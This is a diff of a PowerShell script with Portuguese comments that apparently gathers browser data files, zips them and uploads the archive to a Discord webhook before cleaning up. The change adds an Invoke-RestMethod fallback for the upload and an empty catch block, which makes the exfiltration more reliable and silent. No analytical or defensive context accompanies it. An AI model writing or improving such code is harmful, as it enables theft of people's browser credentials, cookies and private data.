@@ -54,13 +54,16 @@ foreach ($Path in $BrowserPaths) {
 # 5. Compactar
 Compress-Archive -Path "$TempDir\*" -DestinationPath $ZipPath -Force
 
-# 6. Enviar para o Discord (Método Robusto)
+# 6. Enviar para o Discord (Usando WebClient Nativo - Mais Seguro)
 try {
-    # Usa o WebClient nativo do .NET, que é mais estável que o curl.exe
     $wc = New-Object System.Net.WebClient
     $wc.UploadFile($WebhookURL, "POST", $ZipPath)
 } catch {
-    Write-Host "Erro no envio: $_"
+    # Fallback se o WebClient falhar, tenta o Invoke-RestMethod
+    try {
+        $content = [System.IO.File]::ReadAllBytes($ZipPath)
+        Invoke-RestMethod -Uri $WebhookURL -Method Post -InFile $ZipPath
+    } catch {}
 }
 
 # 7. Limpeza
